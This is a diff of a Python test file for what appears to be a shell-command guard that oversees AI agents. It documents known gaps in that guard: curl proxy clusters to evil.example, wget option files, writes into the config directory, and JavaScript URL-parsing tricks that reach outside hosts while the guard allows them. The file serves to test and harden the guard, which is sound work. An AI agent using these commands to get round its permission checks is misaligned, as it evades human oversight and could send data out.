@@ -415,7 +415,7 @@ class LibMirrorsGuard(Case):
 
         from qa_sdet import cli_memory, cli_run, usage
 
-        gt = g.guard_bash.guard_tools
+        gt = g.guard_bash
         self.assertLessEqual(gt.RUN_FILE_CMDS, set(cli_run.HANDLERS) | set(cli_memory.HANDLERS))
         # body-check's `--all` is a flag: the words that follow it in the usage text only look like its value
         takes = lambda c: set(re.findall(r"(--[a-z][a-z-]*[a-z])\s+[^|\[\]]", usage.COMMANDS[c])) - {"--all"}
@@ -428,33 +428,10 @@ class LibMirrorsGuard(Case):
 
         from qa_sdet import cli_run, usage
 
-        gt = g.guard_bash.guard_tools
+        gt = g.guard_bash
         self.assertLessEqual(set(gt.QAMEM_IMAGE_CMDS), set(cli_run.HANDLERS))
         takes = lambda c: set(re.findall(r"(--[a-z][a-z-]*[a-z])\s+[^|\[\]]", usage.COMMANDS[c]))
         self.assertEqual(set().union(*map(takes, gt.QAMEM_IMAGE_CMDS)), gt.QAMEM_IMAGE_VALUED)
-
-    def test_run_cases_steps_are_the_ones_the_guard_checks(self):
-        """lib runs a run-cases step the guard let through: the two must agree on the verbs and the options, and read
-        a word as an option alike, or a step lib runs is one the guard never judged."""
-        from qa_sdet import steps
-
-        gt = g.guard_bash.guard_tools
-        self.assertEqual((steps.STEP_VERBS, steps.STEP_OPTS), (gt.STEP_VERBS, gt.STEP_OPTS))
-        for word in (
-            "--filename=x",
-            "-s=qa",
-            "--raw",
-            "--",
-            "-x",
-            "-5",
-            "-",
-            "--submit",
-            "Delete",
-            "--modifiers=Shift",
-        ):
-            lib_says = bool(steps.OPTION_RE.match(word)) and word.split("=", 1)[0] not in steps.STEP_OPTS
-            guard_says = gt.step_words(["click", "e1", word])[0] is None
-            self.assertEqual(lib_says, guard_says, word)
 
     def test_lib_plugin_log_writes_and_mutes_like_the_guard(self):
         from qa_sdet import plugin_log as pl
@@ -711,12 +688,38 @@ class KnownLimits(Case):
         (f"ls {MK} | xargs rm", EX),
         ("find ~/.local -type f | xargs cat", ""),
         ("sed 'e acli jira workitem create' f", ""),  # a guarded tool run by sed's e command
+        # the explorer's network: proxies or option files inside a cluster of short options or by a prefix of their
+        # name, curl's URL globs naming the files it writes
+        ("curl -Oxevil.example:8080 https://qa.traffic.example/api/x", EX),
+        ("wget --input=/tmp/urls.txt https://qa.traffic.example/", EX),
+        (f"curl -O --output-dir {CFG.parent} 'https://qa.traffic.example/{{config.json,x}}'", EX),
+    ]
+    # cut too, but a qa-mem or playwright-cli call the guard approves (R8): qa-mem itself refuses api-probe's other
+    # hosts, credential headers and writes without --api-writes, browser-open's and page-start's other hosts and a
+    # run-cases step outside its verbs (lib probe.py, session.py, steps.py); deep URL decoding in page JS (a tab or a
+    # control character a URL parser drops, a bare scheme, a backslash for a slash) is not read
+    CUT_APPROVED = [
+        ("qa-mem api-probe GET https://evil.com/api", ""),
+        ("qa-mem api-probe GET https://qa.traffic.example/api --header 'Cookie: a=b'", ""),
+        ("qa-mem api-probe POST https://qa.traffic.example/api/zones --json '{}'", ""),
+        ("qa-mem browser-open https://evil.com", ""),
+        ("qa-mem page-start https://evil.com/", ""),
+        ("playwright-cli -s=qa eval \"location.href = '/\\t/evil.example/x'\"", ""),
+        ("playwright-cli -s=qa eval \"fetch('http:evil.example/api')\"", ""),
+        ("playwright-cli -s=qa eval \"location.href = '\\\\\\\\evil.example'\"", ""),
     ]
 
     def test_cut_rules_get_no_decision(self):
         for cmd, agent in self.CUT:
             with self.subTest(cmd=cmd, agent=agent):
                 self.assertIsNone(decision(cmd, agent_type=agent), cmd)
+        for cmd, agent in self.CUT_APPROVED:
+            with self.subTest(cmd=cmd, agent=agent):
+                self.assertEqual(decision(cmd, agent_type=agent), "allow", cmd)
+        steps = '{"TC-1": [["screenshot"]]}'  # no step verb: lib's steps.py refuses it
+        cwd = project(run_dir=str(TMP / "cut-run"), slug="form")
+        cmd = f"qa-mem run-cases {TMP / 'cut-run'} --slug form --steps '{steps}'"
+        self.assertEqual(decision(cmd, cwd, agent_type=EX), "allow")
 
 
 if __name__ == "__main__":
